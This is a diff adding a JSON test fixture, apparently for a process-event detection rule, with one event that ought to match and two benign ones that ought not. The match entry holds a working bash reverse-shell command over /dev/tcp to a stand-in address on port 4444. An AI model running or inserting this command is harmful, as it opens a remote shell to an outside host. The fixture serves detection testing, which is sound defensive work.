@@ -1,0 +1,18 @@
+{
+  "match": [
+    {
+      "Image": "/usr/bin/bash",
+      "CommandLine": "bash -c 'bash -i >& /dev/tcp/203.0.113.77/4444 0>&1'"
+    }
+  ],
+  "no_match": [
+    {
+      "Image": "/usr/bin/tcpdump",
+      "CommandLine": "tcpdump -i eth0 tcp port 443"
+    },
+    {
+      "Image": "/usr/bin/ls",
+      "CommandLine": "ls -l /dev/tty"
+    }
+  ]
+}
